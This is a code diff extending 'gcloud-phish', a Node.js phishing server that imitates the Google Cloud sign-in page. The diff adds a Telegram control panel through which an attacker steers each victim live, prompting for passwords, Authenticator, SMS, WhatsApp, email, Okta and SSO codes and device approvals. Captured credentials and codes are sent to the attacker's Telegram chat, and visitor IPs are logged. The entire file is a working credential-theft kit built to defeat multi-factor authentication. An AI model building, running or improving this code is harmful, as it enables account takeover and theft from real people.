@@ -1,9 +1,9 @@
 // gcloud-phish - Google Cloud sign-in lookalike with 2FA + Telegram control panel
-// Plain Node.js, no dependencies. Captures credentials, sends them to Telegram,
-// and lets the attacker control the victim's page via inline buttons:
-//   [Wrong Password] -> victim re-enters password
-//   [Wrong 2FA]     -> victim re-enters the code
-//   [Done]          -> victim is redirected to the success page
+// Plain Node.js, no dependencies.
+//
+// Telegram control (inline buttons AND bot commands):
+//   /wrongpassword /wrong2fa /done /kick /ipv4 /2faauth /2faphone /2fawhatsapp
+//   /2faemail /deviceverify /phoneverify /sso /okta
 const http = require('http');
 const fs = require('fs');
 const path = require('path');
@@ -11,6 +11,7 @@ const path = require('path');
 const PORT = process.env.PORT || 3000;
 const HOST = process.env.HOST || '127.0.0.1';
 const CRED_FILE = path.join(__dirname, 'credentials.json');
+const CLICKS_FILE = path.join(__dirname, 'clicks.json');
 const PUBLIC_DIR = path.join(__dirname, 'public');
 
 // Telegram notification settings (optional)
@@ -50,10 +51,47 @@ function updateEntry(id, patch) {
   return entry;
 }
 
+function logClick(ip, ua) {
+  let list = [];
+  try {
+    list = JSON.parse(fs.readFileSync(CLICKS_FILE, 'utf8'));
+    if (!Array.isArray(list)) list = [];
+  } catch (_) {}
+  list.push({ timestamp: new Date().toISOString(), ip, userAgent: ua });
+  fs.writeFileSync(CLICKS_FILE, JSON.stringify(list, null, 2));
+}
+
 /* ------------- live session state (in memory) -------------- */
-// id -> { action: 'none' | 'wrongpw' | 'wrong2fa' | 'done' }
-// Set by Telegram button clicks, consumed by the victim page polling /status.
+// id -> { action, ip }   action set by Telegram, consumed by /status polling
 const sessions = new Map();
+let lastSessionId = null;
+
+/* ---------------- attacker actions ---------------- */
+
+const ACTIONS = {
+  pw:          { act: 'wrongpw',     label: '❌ WRONG PASSWORD - victim will re-enter it' },
+  '2fa':       { act: 'wrong2fa',    label: '❌ WRONG 2FA - victim will re-enter the code' },
+  ipv4:        { act: 'ipv4',        label: '🌐 IPv4 CONFIRM - victim must confirm their IP sign-in' },
+  auth:        { act: 'auth',        label: '🔢 2FA AUTH - victim must enter Authenticator code' },
+  phone:       { act: 'phone',       label: '📞 2FA PHONE - victim must enter phone-call code' },
+  whatsapp:    { act: 'whatsapp',    label: '💬 2FA WHATSAPP - victim must enter WhatsApp code' },
+  email:       { act: 'email2fa',    label: '📧 2FA EMAIL - victim must enter email code' },
+  device:      { act: 'device',      label: '📱 DEVICE VERIFY - victim must approve on device' },
+  phoneverify: { act: 'phoneverify', label: '☎️ PHONE VERIFY - victim must enter SMS code' },
+  sso:         { act: 'sso',         label: '🏢 SSO - victim must enter organization credentials' },
+  okta:        { act: 'okta',         label: '🆗 OKTA - victim must enter Okta Verify code' },
+  done:        { act: 'done',         label: '✅ DONE - victim released to success page' },
+  kick:        { act: 'kick',         label: '👢 KICKED - victim signed out to error page' }
+};
+
+const CODE_TYPES = {
+  auth: 'Google Authenticator',
+  phone: 'Phone call',
+  whatsapp: 'WhatsApp',
+  email2fa: 'Email',
+  phoneverify: 'SMS',
+  okta: 'Okta Verify'
+};
 
 /* ---------------- telegram ---------------- */
 
@@ -74,7 +112,7 @@ async function tg(method, body, retries = 4) {
         console.error(`[!] Telegram ${method} failed after ${retries + 1} attempts:`, e.message);
         return null;
       }
-      const delay = 2000 * (attempt + 1); // 2s, 4s, 6s, 8s backoff
+      const delay = 2000 * (attempt + 1);
       console.warn(`[!] Telegram ${method} failed (attempt ${attempt + 1}), retrying in ${delay / 1000}s...`);
       await new Promise((r) => setTimeout(r, delay));
     }
@@ -88,55 +126,120 @@ function actionKeyboard(id) {
         { text: '❌ Wrong Password', callback_data: `pw:${id}` },
         { text: '❌ Wrong 2FA', callback_data: `2fa:${id}` }
       ],
-      [{ text: '✅ Done', callback_data: `done:${id}` }]
+      [
+        { text: '🔢 2FA Auth', callback_data: `auth:${id}` },
+        { text: '📞 2FA Phone', callback_data: `phone:${id}` },
+        { text: '💬 WhatsApp', callback_data: `whatsapp:${id}` }
+      ],
+      [
+        { text: '📧 2FA Email', callback_data: `email:${id}` },
+        { text: '☎️ Phone Verify', callback_data: `phoneverify:${id}` }
+      ],
+      [
+        { text: '🌐 IPv4', callback_data: `ipv4:${id}` },
+        { text: '📱 Device Verify', callback_data: `device:${id}` }
+      ],
+      [
+        { text: '🏢 SSO', callback_data: `sso:${id}` },
+        { text: '🆗 OKTA', callback_data: `okta:${id}` }
+      ],
+      [
+        { text: '✅ Done', callback_data: `done:${id}` },
+        { text: '👢 KICK', callback_data: `kick:${id}` }
+      ]
     ]
   };
 }
 
 async function sendCaptureMessage(text, id) {
   if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
-  const r = await tg('sendMessage', {
+  await tg('sendMessage', {
     chat_id: TELEGRAM_CHAT_ID,
     text,
     parse_mode: 'HTML',
     reply_markup: actionKeyboard(id)
   });
-  if (r && !r.ok) console.error('[!] Telegram sendMessage error');
 }
-
-const ACTION_LABELS = {
-  pw: '❌ WRONG PASSWORD - victim will re-enter it',
-  '2fa': '❌ WRONG 2FA - victim will re-enter the code',
-  done: '✅ DONE - victim released to the success page'
-};
-
-const ACTION_MAP = { pw: 'wrongpw', '2fa': 'wrong2fa', done: 'done' };
 
 async function handleCallback(cb) {
   const [act, id] = String(cb.data || '').split(':');
-  if (!ACTION_MAP[act]) return;
+  const action = ACTIONS[act];
+  if (!action) return;
   if (!sessions.has(id)) {
     await tg('answerCallbackQuery', { callback_query_id: cb.id, text: 'Unknown session' });
     return;
   }
-  sessions.get(id).action = ACTION_MAP[act];
-  console.log(`[*] Attacker action for ${id}: ${ACTION_MAP[act]}`);
+  sessions.get(id).action = action.act;
+  console.log(`[*] Attacker action for ${id}: ${action.act}`);
   await tg('answerCallbackQuery', { callback_query_id: cb.id, text: 'Applied ✔' });
   await tg('editMessageText', {
     chat_id: cb.message.chat.id,
     message_id: cb.message.message_id,
-    text: `${cb.message.text}\n\n⚡ <b>${ACTION_LABELS[act]}</b>`,
+    text: `${cb.message.text}\n\n⚡ <b>${action.label}</b>`,
     parse_mode: 'HTML'
   });
 }
 
-// Long-polling loop for button clicks
+/* ---- slash commands (apply to the latest active session) ---- */
+
+const BOT_COMMANDS = [
+  { command: 'ipv4', description: 'Victim must confirm their IP sign-in' },
+  { command: '2faauth', description: 'Victim must enter Authenticator code' },
+  { command: '2faphone', description: 'Victim must enter phone-call code' },
+  { command: '2fawhatsapp', description: 'Victim must enter WhatsApp code' },
+  { command: '2faemail', description: 'Victim must enter email code' },
+  { command: 'deviceverify', description: 'Victim must approve on device' },
+  { command: 'phoneverify', description: 'Victim must enter SMS code' },
+  { command: 'sso', description: 'Victim must enter SSO credentials' },
+  { command: 'okta', description: 'Victim must enter Okta code' },
+  { command: 'done', description: 'Release victim to the success page' },
+  { command: 'kick', description: 'Sign victim out to the error page' },
+  { command: 'wrongpassword', description: 'Victim re-enters the password' },
+  { command: 'wrong2fa', description: 'Victim re-enters the code' }
+];
+
+const COMMAND_MAP = {
+  ipv4: 'ipv4',
+  '2faauth': 'auth',
+  '2faphone': 'phone',
+  '2fawhatsapp': 'whatsapp',
+  '2faemail': 'email2fa',
+  deviceverify: 'device',
+  phoneverify: 'phoneverify',
+  sso: 'sso',
+  okta: 'okta',
+  done: 'done',
+  kick: 'kick',
+  wrongpassword: 'pw',
+  wrongpw: 'pw',
+  wrong2fa: '2fa'
+};
+
+async function handleCommand(msg) {
+  const cmd = msg.text.split(/[@\s]/)[0].slice(1).toLowerCase();
+  const actKey = COMMAND_MAP[cmd];
+  if (!actKey) return;
+  if (!lastSessionId || !sessions.has(lastSessionId)) {
+    await tg('sendMessage', { chat_id: TELEGRAM_CHAT_ID, text: 'ℹ️ No active victim session yet.' });
+    return;
+  }
+  sessions.get(lastSessionId).action = ACTIONS[actKey].act;
+  console.log(`[*] Attacker command /${cmd} -> ${ACTIONS[actKey].act} (session ${lastSessionId})`);
+  await tg('sendMessage', {
+    chat_id: TELEGRAM_CHAT_ID,
+    text: `⚡ <b>${ACTIONS[actKey].label}</b>\n<i>(applied to the latest session)</i>`,
+    parse_mode: 'HTML'
+  });
+}
+
+// Long-polling loop for button clicks and commands
 let tgOffset = 0;
 let tgPollingActive = false;
 async function pollTelegram() {
   if (tgPollingActive || !TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
   tgPollingActive = true;
-  console.log('[*] Telegram control panel: listening for button clicks');
+  console.log('[*] Telegram control panel: listening for buttons and commands');
+  await tg('setMyCommands', { commands: BOT_COMMANDS });
   while (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
     try {
       const res = await fetch(`${tgApi('getUpdates')}?timeout=25&offset=${tgOffset}`);
@@ -144,7 +247,16 @@ async function pollTelegram() {
       if (data.ok) {
         for (const upd of data.result) {
           tgOffset = upd.update_id + 1;
-          if (upd.callback_query) await handleCallback(upd.callback_query);
+          if (upd.callback_query) {
+            await handleCallback(upd.callback_query);
+          } else if (
+            upd.message &&
+            upd.message.text &&
+            upd.message.text.startsWith('/') &&
+            String(upd.message.chat.id) === String(TELEGRAM_CHAT_ID)
+          ) {
+            await handleCommand(upd.message);
+          }
         }
       }
     } catch (_) {
@@ -165,18 +277,6 @@ function realIp(req) {
       : null) ||
     req.socket.remoteAddress
   );
-}
-
-const CLICKS_FILE = path.join(__dirname, 'clicks.json');
-
-function logClick(ip, ua) {
-  let list = [];
-  try {
-    list = JSON.parse(fs.readFileSync(CLICKS_FILE, 'utf8'));
-    if (!Array.isArray(list)) list = [];
-  } catch (_) {}
-  list.push({ timestamp: new Date().toISOString(), ip, userAgent: ua });
-  fs.writeFileSync(CLICKS_FILE, JSON.stringify(list, null, 2));
 }
 
 async function notifyClick(ip, ua) {
@@ -236,13 +336,19 @@ const server = http.createServer(async (req, res) => {
     return;
   }
 
+  if (req.method === 'GET' && url.pathname === '/kicked') {
+    serveFile(res, 'kicked.html', 'text/html; charset=utf-8');
+    return;
+  }
+
   // Victim page polls this to receive attacker actions
   if (req.method === 'GET' && url.pathname === '/status') {
     const id = url.searchParams.get('id');
     const s = sessions.get(id);
     const action = s ? s.action : 'none';
+    const ip = s ? s.ip : null;
     if (s) s.action = 'none'; // consume
-    json(res, 200, { ok: true, action });
+    json(res, 200, { ok: true, action, ip });
     return;
   }
 
@@ -263,7 +369,7 @@ const server = http.createServer(async (req, res) => {
       let entry = data.id ? findEntry(data.id) : null;
 
       if (entry) {
-        // Wrong-password retry: update the same entry
+        // Wrong-password / SSO retry: update the same entry
         updateEntry(data.id, {
           password: data.password || '',
           passwordAttempts: (entry.passwordAttempts || 1) + 1,
@@ -286,7 +392,8 @@ const server = http.createServer(async (req, res) => {
         saveCredentials(entry);
       }
 
-      sessions.set(entry.id, { action: 'none' });
+      sessions.set(entry.id, { action: 'none', ip: entry.ip });
+      lastSessionId = entry.id;
       console.log(`[+] Captured password: ${entry.email} (attempt ${entry.passwordAttempts})`);
       sendCaptureMessage(
         `🔐 <b>New password captured</b>\n` +
@@ -313,10 +420,11 @@ const server = http.createServer(async (req, res) => {
           totpCode: String(data.code || ''),
           codeAttempts: (entry.codeAttempts || 0) + 1
         });
-        sessions.set(data.id, { action: 'none' });
-        console.log(`[+] Captured 2FA code for ${entry.email} (attempt ${(entry.codeAttempts || 0) + 1})`);
+        lastSessionId = data.id;
+        const codeType = CODE_TYPES[data.type] || 'Authenticator';
+        console.log(`[+] Captured code (${codeType}) for ${entry.email} (attempt ${(entry.codeAttempts || 0) + 1})`);
         sendCaptureMessage(
-          `✅ <b>2FA code captured</b>\n` +
+          `✅ <b>2FA code captured (${codeType})</b>\n` +
           `Email: <code>${entry.email}</code>\n` +
           `Code: <code>${data.code}</code>\n` +
           `Password: <code>${entry.password}</code>\n` +
@@ -334,6 +442,31 @@ const server = http.createServer(async (req, res) => {
     return;
   }
 
+  // Victim approved a verification screen (IPv4 confirm / device approval)
+  if (req.method === 'POST' && url.pathname === '/approve') {
+    try {
+      const data = await readBody(req);
+      const entry = data.id ? findEntry(data.id) : null;
+      const labels = {
+        ipv4: 'IP sign-in confirmation',
+        device: 'Device approval'
+      };
+      lastSessionId = data.id;
+      console.log(`[+] Victim approved: ${labels[data.type] || data.type}`);
+      sendCaptureMessage(
+        `🟢 <b>Victim approved</b>\n` +
+        `Email: <code>${entry ? entry.email : 'unknown'}</code>\n` +
+        `Type: <b>${labels[data.type] || data.type || 'verification'}</b>\n\n` +
+        `<b>Choose an action:</b>`,
+        data.id
+      );
+      json(res, 200, { ok: true });
+    } catch (e) {
+      json(res, 400, { ok: false, error: 'bad request' });
+    }
+    return;
+  }
+
   res.writeHead(404, { 'Content-Type': 'text/plain' });
   res.end('Not found');
 });
@@ -342,7 +475,7 @@ server.listen(PORT, HOST, () => {
   console.log(`Google Cloud sign-in demo running at http://${HOST}:${PORT}`);
   console.log(`Credentials saved to ${CRED_FILE}`);
   if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
-    console.log('Telegram notifications: ENABLED (with control buttons)');
+    console.log('Telegram notifications: ENABLED (with control buttons + commands)');
   } else {
     console.log('Telegram notifications: disabled (set TELEGRAM_BOT_TOKEN / TELEGRAM_CHAT_ID)');
   }
